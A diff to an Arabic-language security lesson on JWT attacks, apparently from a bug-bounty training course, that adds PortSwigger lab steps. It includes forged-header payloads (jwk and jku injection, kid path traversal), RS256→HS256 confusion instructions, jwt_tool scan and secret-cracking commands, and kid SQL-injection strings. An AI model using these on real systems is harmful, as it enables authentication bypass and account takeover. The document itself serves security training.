@@ -78,10 +78,52 @@ flowchart TD
 - في مختبر **`PortSwigger JWT`** (`LAB-012`)، تدرب على تشخيص هذه الأخطاء بأمان.
 - تذكّر دائمًا قاعدة `OPSEC`: لا تفك رموز برامج حقيقية على مواقع خارجية!
 
-## خطوات التطبيق العملية
+## خطوات التطبيق العملية وطلبات `JWT` الخام (`JWT Editor` / `jwt_tool` في `LAB-012`)
 
-1. أكمل الدروس المتقدمة في قسم `JWT attacks` على `PortSwigger Academy` (`LAB-012`).
-2. راجع كود تهيئة `JWKS` في مشروع تجريبي للتأكد من تثبيت `ISSUER`, `AUDIENCE`, و`JWKS_URL`.
+1. ثبّت إضافة **`JWT Editor`** من `BApp Store` (وتكملها أداة `jwt_tool` من `CLI` لفحص الحالات الجماعية محليًا) وحلّ مختبرات [LAB-012](../../../02_labs/remote/LAB-012/brief.md): `jwk` header injection ← `jku` header injection ← `kid` path traversal ← `algorithm confusion` (`RS256 → HS256`).
+2. **أمثلة رؤوس `JWT` خام مفكوكة لنمذجة كل هجوم داخل المختبر:**
+
+```json
+// 1) تضمين مفتاح العام الخاص بك داخل رأس jwk (JWT authentication bypass via jwk header injection):
+{
+  "alg": "RS256",
+  "typ": "JWT",
+  "jwk": { "kty": "RSA", "kid": "attacker-key-1", "n": "<YOUR_PUBLIC_N>", "e": "AQAB" }
+}
+
+// 2) توجيه الخادم نحو JWKS تتحكم به (على Exploit Server في المختبر):
+{
+  "alg": "RS256",
+  "typ": "JWT",
+  "kid": "attacker-key-1",
+  "jku": "https://EXPLOIT_SERVER.exploit-server.net/jwks.json"
+}
+
+// 3) اجتياز مسار في kid وتوقيع HS256 بسلسلة فارغة مطابقة لمحتوى /dev/null:
+{
+  "alg": "HS256",
+  "typ": "JWT",
+  "kid": "../../../../dev/null"
+}
+```
+
+*(لتحويل **`RS256 → HS256`** عمليًا: اجلب المفتاح العام من `/.well-known/jwks.json` أو `/jwks.json`، حوّله إلى `PEM` بالضبط المطابق لما يستخدمه الخادم — أحيانًا `PKCS#1` مقابل `PKCS#8` أو بوجود `\n` أخير! — ثم استخدم `JWT Editor → New Symmetric Key` بحفظ بايتات الـ `PEM` المرمّزة `Base64` ووقّع بـ `HS256` مع تغيير `"sub":"administrator"`).*
+
+3. **فحوص `jwt_tool` السريعة (على رمز مختبر أو حسابك التجريبي محليًا — لا تستخدم مواقع فك خارجية أبدًا!):**
+
+```bash
+# فحص سريع لتبديل الخوارزمية (alg:none + Key Confusion + ضعف سر HS256):
+python3 jwt_tool.py "$LAB_JWT" -M at -t https://LAB_HOST.web-security-academy.net/admin -rc "session=$LAB_JWT"
+
+# استهداف قاموس صغير لكشف سر HS256 ضعيف داخل المختبر:
+python3 jwt_tool.py "$LAB_JWT" -C -d /path/to/small-secrets.txt
+```
+
+4. **فحص حالات الحافة ومزالق `Triage`:**
+   - **تبديل `typ` و`aud` بين خدمات `Microservices`:** جرّب أخذ `ID Token` وإرساله لـ `API` تطلب `Access Token`، أو أخذ `Access Token` من خدمة `staging`/تطبيق جوال وتمريره لنقطة إدارية (`Cross-Service Replay`).
+   - **`kid` وحقن `SQL` أو `Command Injection`:** إذا أعاد الخادم `500` عند إرسال `kid: "'"` أو `kid: "test' UNION SELECT 'KEY'--"`، اختبر التحقق بتوقيع متطابق مع `'KEY'`.
+   - **تقارير `HackerOne` حقيقية للتشريح:** [8x8 #3800870](https://hackerone.com/reports/3800870) (`RS256 → HS256 Confusion`) · [IBB / Argo CD #1889161](https://hackerone.com/reports/1889161) (`Missing aud Check`).
+   - **مزلقة `Triage`:** الإبلاغ عن «`JWT` لا يحوي `exp` قصيرًا» أو «أستطيع فك `Payload` بـ `Base64`» يُغلق `Informative/N/A` فورًا؛ `JWT` موقَّع لا مُشفَّر (`JWS` ≠ `JWE`)! يجب إثبات تزوير توقيع أو `Replay` عبر خدمة أخرى أو تصعيد صلاحية فعلي.
 
 ## المختبر ورابطه وطريقة تشغيله
 
@@ -106,10 +148,10 @@ flowchart TD
 ## مصادر مرجعية محققة
 
 - `SRC-0011`: [RFC 8725 — JWT Best Current Practices](https://www.rfc-editor.org/rfc/rfc8725.html).
-- `SRC-0033`: [OWASP SSRF Prevention Cheat Sheet](http://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html).
+- `SRC-0033`: [OWASP SSRF Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html).
 - `SRC-0046`: [OWASP JWT Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/JSON_Web_Token_Cheat_Sheet.html).
 - `SRC-0078`: [PortSwigger JWT Attacks](https://portswigger.net/web-security/jwt).
 
 ## شرط الإتقان القابل للقياس
 
-تُعد متقنًا لهذا الدرس إذا استطعت: (1) شرح أخطار `jwk`, `jku`, `x5u`, `kid`، (2) تصميم مسار تحقق `JWKS` ثابت ومقاوم لإساءة التحديث، (3) مقارنة `Opaque Token` و`JWT` لحالات الحساسية العالية، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
+تُعد متقنًا لهذا الدرس (`Hunting-First`) إذا استطعت: (1) حلّ مختبرين على الأقل من **`JWT`** في [LAB-012](../../../02_labs/remote/LAB-012/brief.md) (`Solved`) — أحدهما `jwk`/`jku` أو `kid` والآخر `RS256 → HS256` — وحفظ الرمز والطلب الخام، (2) شرح أخطار `aud`/`typ`/`Cross-Service Replay` ومقارنة `Opaque Token`، (3) كتابة تقرير موجز يتجنب مصيدة «`JWT` قابل للفك» *(تصميم `JWKS` الثابت إضافة اختيارية +1)*، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
